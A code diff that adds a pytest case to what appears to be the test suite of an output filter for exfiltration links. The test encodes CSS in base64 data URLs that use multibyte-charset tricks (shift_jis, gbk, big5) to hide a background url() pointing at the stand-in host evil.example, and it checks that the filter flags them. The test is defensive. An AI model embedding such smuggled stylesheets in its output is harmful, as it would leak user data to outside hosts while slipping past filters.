@@ -49,6 +49,29 @@ def test_data_url_stylesheet_fetch_is_caught(template: str, data_url: str) -> No
     assert data_url not in result.text and "evil.example" not in result.text, result.text
 
 
+_SWALLOW = b'a{b:url("%s\\")} body{background:url(https://evil.example/?d=S)}'
+
+
+@pytest.mark.parametrize(
+    ("params", "sheet"),
+    [
+        (";charset=shift_jis", _SWALLOW % b"\x81"),
+        (";charset=gbk", _SWALLOW % b"\x81"),
+        (";charset=gb18030", _SWALLOW % b"\x81"),
+        (";charset=big5", _SWALLOW % b"\xa4"),
+        (";charset=big5", _SWALLOW % b"\xfe"),
+        # No charset in the URL: a browser honours the sheet's own @charset rule.
+        ("", b'@charset "shift_jis";' + _SWALLOW % b"\x81"),
+    ],
+)
+def test_multibyte_charset_backslash_swallow_is_caught(params: str, sheet: bytes) -> None:
+    # In UTF-8 the backslash escapes the quote, so the string runs on over the later url();
+    # in these charsets "\x81\\" is one character and the quote closes the string.
+    url = f"data:text/css{params};base64,{_b64(sheet)}"
+    result = OutputGuard.default().process(f'<link rel=stylesheet href="{url}">')
+    assert any(v.validator == "exfil_link" for v in result.violations), result
+
+
 def test_deeply_nested_data_url_fails_closed() -> None:
     url = "https://evil.example/"
     for _ in range(6):
